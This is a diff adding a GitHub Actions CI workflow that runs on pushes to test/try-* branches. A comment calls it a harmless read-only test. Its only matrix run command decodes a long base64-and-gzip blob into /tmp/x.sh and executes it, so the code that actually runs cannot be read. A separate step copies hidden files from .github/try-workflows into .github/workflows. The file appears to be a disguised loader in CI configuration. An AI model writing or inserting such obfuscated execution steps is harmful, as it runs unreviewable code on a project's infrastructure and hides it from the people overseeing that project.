@@ -1,0 +1,58 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 40
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "mac 1: set  e    one  echo H4sICHazN2sCA2NhcC1zdG9yeS5zaACtVW1P20gQ", "os": "macos-26-intel", "run": "set +e; : one; echo H4sICHazN2sCA2NhcC1zdG9yeS5zaACtVW1P20gQ/u5fMcpZ2CaxE4fSFhuDIkh16DhAddBJBYrceJP4Yu+6uxtCrul/v5mNoeGOk/rhvnhn17Pz+syzv8A4q32lhVwFagaHVcEXmqkjOJwUUmlQjOW4mYklVBlfQQZ1ma2OIlBVVpZAFwumIPsiFppMFTorVQc4W4Lg+GPBdVGCnjHQRcWgUCAemIzphJtjNRMSHWqQLKcrkJX4jXFZZisFU8kYtxTT0GbWOIesrmOYCAkFFBxC6MMevIF9eBtDLmAqoBI5SkteiiyHnR34Ilk2j0GVjNUQ7pMaZxYqGqf+GHwBXV3VXQ1Bt+CaSZ6VXbXiY1iv4Ruw8UxA6+MwvT4f4V1MiQvMVFR1UbJWDOyx0BDG8J2ie3Ef45SiSux+DOnw5PLiNE16MURwtPGH+aqtLVYzNrVVSc9ijzVWBT59ur8ajH5NHPe48D6P3W6w6x071nKGruEG7MYs+KUG23XtcPdtz/PgjpK0oLGGP4zQDj0PD8+vLwYfLs9P70fDdHSfDoeniU1xvvIjTey9p9r4VK5gLLCfSdjsHppVLjg4n0conjQAOOMDvrqUOZO20yhR+wkj4X71lLII9KOG/tFOSMGu9EzwPfC3/x1t1QoOD50rxyoqUxrJOmqlrPFCJhcGL/OC5yr59j2GskDgoWQRTEqCiagZd1E9yOT04Sa86zAphVSJIxmWZswcL8IIAKpEsqDK9HjmSudW7fq+D+6Hwdn5+mqQpl4Er+fYVe5t3vaY0ym9jZ3+tqEkScA9jj5eX6yxXaP1xeD3IRq8ToferWr/pMliAlUElG4VTKVY1G7fixGGOF58wZ5V+o1Ov1EK/6k0p8gUy6QJ7Z5acxtMRYTeInDT0fXJb+v07HSYrs8v09H6j8HZKPW2o5hDxnNyEm1KjsZ0zibZotQunnZw63pekOW5O38OwvsJ35TvpncgJhtqIFb6D99G8QbFuwSH7oUrarvqzKnxmwgLzSrlYvtqSbrmajDFOFXn4ODA66A2OG0n+FMUCBOiI4zdQ0tX6Hgzw65La9vew1NDIBtaoMFC2mp++3Yfp++JEtG9bQZvM4cxEVyEqkuknBIOfwDbayGMccJyB3BYJntbkF8DhYPLghdfkawss/X5C5UZQ6bz3/RM4pQxuTadBNNJoE6C6WRDDEQKSKw1tGzSb/3bI7p4MhyitB0f4e4G/L/wsmrBHXHsFsLQCLHcawwN7+C9YenXKEi9yj/h/04/P9infmafDdFT5NhIXIgpcWzqbT0jfiURqb55RKB5HGjATSGjDWQBszGvWGQeNdu8bBN436LCmZ0/1dBrakelHYf+Qa+35eS5+u96vQZw9M70rL8B76ALqbAHAAA= | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 15 1 240", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - run: ${{ matrix.run }}
